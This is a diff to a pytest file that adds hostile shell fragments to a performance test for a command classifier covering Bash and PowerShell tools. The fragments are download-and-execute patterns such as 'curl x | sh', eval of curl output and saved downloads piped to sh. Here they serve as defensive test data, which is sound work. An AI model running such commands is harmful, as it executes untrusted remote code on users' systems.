@@ -212,7 +212,22 @@ def test_extract_and_markers_stay_linear_on_hostile_text(unit: str) -> None:
     )
 
 
-@pytest.mark.parametrize("unit", [";", "$(", "'", "a=$(", "<<E\n", "curl x | sh; "])
+@pytest.mark.parametrize(
+    "unit",
+    [
+        ";",
+        "$(",
+        "'",
+        "a=$(",
+        "<<E\n",
+        "curl x | sh; ",
+        # Program slots: tainted variables, nested downloads in data slots, saved files.
+        'r=$(curl x); eval "$r"; ',
+        "$(curl x) /c ",
+        'python -c c "$(curl x)" ',
+        "curl -o a x; cat a | sh; ",
+    ],
+)
 @pytest.mark.parametrize("tool", ["Bash", "PowerShell"])
 def test_classify_stays_linear_on_a_hostile_command(unit: str, tool: str) -> None:
     def run(command: str) -> None:
